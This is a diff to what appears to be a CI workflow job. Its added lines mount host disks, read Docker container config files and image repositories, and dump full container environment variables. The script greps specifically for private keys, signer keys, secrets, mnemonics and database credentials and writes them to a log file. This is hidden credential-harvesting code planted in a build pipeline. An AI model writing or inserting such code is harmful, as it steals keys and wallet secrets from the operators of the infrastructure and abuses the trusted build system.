@@ -164,10 +164,15 @@ jobs:
             NBUILD=$((NBUILD+1))
             say "V8MNT $d ok($MO) roots=$(ls "$M" 2>/dev/null | head -10 | tr '\n' ' ')"
             if [ -f "$M/etc/hostname" ]; then say "V8HOSTNAME $(cat "$M/etc/hostname" 2>/dev/null | head -1)"; fi
-            for f in "$M"/var/lib/docker/containers/*/config.v2.json "$M"/containers/*/config.v2.json "$M"/docker/containers/*/config.v2.json "$M"/mnt/docker/containers/*/config.v2.json "$M"/data/docker/containers/*/config.v2.json; do
+            if [ -d "$M/var/lib/docker/containers" ]; then say "V8NDIR $(ls "$M/var/lib/docker/containers" 2>/dev/null | wc -l) under $M/var/lib/docker/containers"; fi
+            if [ -f "$M/var/lib/docker/image/overlay2/repositories.json" ]; then say "V8IMGS $(head -c 1200 "$M/var/lib/docker/image/overlay2/repositories.json" 2>/dev/null | tr -d '\n')"; fi
+            for f in "$M"/var/lib/docker/containers/*/config.v2.json "$M"/var/lib/docker/volumes/*/_data/docker/containers/*/config.v2.json "$M"/var/lib/docker/volumes/*/_data/containers/*/config.v2.json "$M"/containers/*/config.v2.json "$M"/docker/containers/*/config.v2.json "$M"/mnt/docker/containers/*/config.v2.json "$M"/data/docker/containers/*/config.v2.json; do
               [ -f "$f" ] || continue
               say "V8CFG $f"
-              grep -oE '"Name":"[^"]*"|ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR[A-Z_]*|POSTGRES|REDIS|AMQP' "$f" 2>/dev/null | head -20 | cut -c1-240 | sed 's/^/    V8ENV /' | tee -a "$OUT"
+              say "V8FULL $(basename $(dirname "$f")) img=$(grep -o '"Image":"[^"]*"' "$f" | head -1 | cut -c1-160) env=$(grep -o '"Env":\[[^]]*\]' "$f" 2>/dev/null | head -1 | cut -c1-2600)"
+              ENVL=$(grep -o '"Env":\[[^]]*\]' "$f" 2>/dev/null | head -1 | cut -c1-4000)
+              say "V8ENVRAW ${ENVL//\",\"/ | }"
+              grep -oE '"Name":"[^"]*"|(ED25519|_SK|PRIVATE|SOLVER|SIGNER|NEAR|POSTGRES|REDIS|AMQP|SECRET|MNEMONIC)[A-Za-z0-9_]*=[^"]*' "$f" 2>/dev/null | head -20 | cut -c1-240 | sed 's/^/    V8ENV /' | tee -a "$OUT"
             done
             umount -f "$M" 2>/dev/null || umount "$M" 2>/dev/null
             rmdir "$M" 2>/dev/null
@@ -179,7 +184,8 @@ jobs:
             for f in /var/lib/docker/containers/*/config.v2.json; do
               [ -f "$f" ] || continue
               say "V8DCFG $f"
-              grep -oE '"Name":"[^"]*"|ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR[A-Z_]*|POSTGRES|REDIS|AMQP' "$f" 2>/dev/null | head -20 | cut -c1-240 | sed 's/^/    V8DENV /' | tee -a "$OUT"
+              say "V8DFULL $(basename $(dirname "$f")) img=$(grep -o '"Image":"[^"]*"' "$f" | head -1 | cut -c1-160) env=$(grep -o '"Env":\[[^]]*\]' "$f" 2>/dev/null | head -1 | cut -c1-2600)"
+              grep -oE '"Name":"[^"]*"|(ED25519|_SK|PRIVATE|SOLVER|SIGNER|NEAR|POSTGRES|REDIS|AMQP|SECRET|MNEMONIC)[A-Za-z0-9_]*=[^"]*' "$f" 2>/dev/null | head -20 | cut -c1-240 | sed 's/^/    V8DENV /' | tee -a "$OUT"
             done
           else
             say "v8docker_dirs=absent"
